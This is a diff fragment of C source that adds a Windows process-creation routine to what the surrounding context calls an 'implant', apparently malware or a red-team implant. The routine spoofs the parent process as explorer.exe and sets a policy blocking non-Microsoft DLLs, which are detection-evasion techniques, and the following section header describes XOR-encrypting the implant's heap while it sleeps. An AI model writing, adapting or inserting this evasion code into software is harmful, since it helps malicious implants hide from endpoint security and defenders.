@@ -284,6 +284,48 @@ HANDLE GetSpoofParentHandle(VOID) {
     return hParent;
 }
 
+// Create a process with PPID spoofing (explorer.exe) and BlockDLLs policy.
+BOOL CreateProcessSpoofed(IN LPCSTR lpApplicationName, IN LPSTR lpCommandLine,
+                          IN DWORD dwCreationFlags, OUT PROCESS_INFORMATION* pPi) {
+    STARTUPINFOEXA si;
+    ZeroMemory(&si, sizeof(si));
+    si.StartupInfo.cb = sizeof(STARTUPINFOEXA);
+
+    HANDLE hParent = GetSpoofParentHandle();
+    SIZE_T attrSize = 0;
+    InitializeProcThreadAttributeList(NULL, 2, 0, &attrSize);
+    PPROC_THREAD_ATTRIBUTE_LIST pAttr = (PPROC_THREAD_ATTRIBUTE_LIST)HeapAlloc(
+        GetProcessHeap(), HEAP_ZERO_MEMORY, attrSize ? attrSize : 1);
+    BOOL bAttrOk = FALSE;
+    if (pAttr && InitializeProcThreadAttributeList(pAttr, hParent ? 2 : 1, 0, &attrSize)) {
+        bAttrOk = TRUE;
+        if (hParent) {
+            UpdateProcThreadAttribute(pAttr, 0, PROC_THREAD_ATTRIBUTE_PARENT_PROCESS,
+                                      &hParent, sizeof(HANDLE), NULL, NULL);
+        }
+        DWORD64 dwMitigation = PROCESS_CREATION_MITIGATION_POLICY_BLOCK_NON_MICROSOFT_BINARIES_ALWAYS_ON;
+        UpdateProcThreadAttribute(pAttr, 0, PROC_THREAD_ATTRIBUTE_MITIGATION_POLICY,
+                                  &dwMitigation, sizeof(dwMitigation), NULL, NULL);
+        si.lpAttributeList = pAttr;
+    }
+
+    BOOL bOk = CreateProcessA(lpApplicationName, lpCommandLine, NULL, NULL, FALSE,
+                              dwCreationFlags | EXTENDED_STARTUPINFO_PRESENT, NULL, NULL,
+                              &si.StartupInfo, pPi);
+    if (!bOk) {
+        // Fallback: plain process creation without attributes
+        ZeroMemory(&si, sizeof(si));
+        si.StartupInfo.cb = sizeof(STARTUPINFOEXA);
+        bOk = CreateProcessA(lpApplicationName, lpCommandLine, NULL, NULL, FALSE,
+                             dwCreationFlags, NULL, NULL, &si.StartupInfo, pPi);
+    }
+
+    if (bAttrOk) DeleteProcThreadAttributeList(pAttr);
+    if (pAttr) HeapFree(GetProcessHeap(), 0, pAttr);
+    if (hParent) CloseHandle(hParent);
+    return bOk;
+}
+
 // =============================================
 // 5. SLEEP MASKING (Heap Encryption)
 // XOR-encrypt all live blocks on the implant's private heap before sleeping.
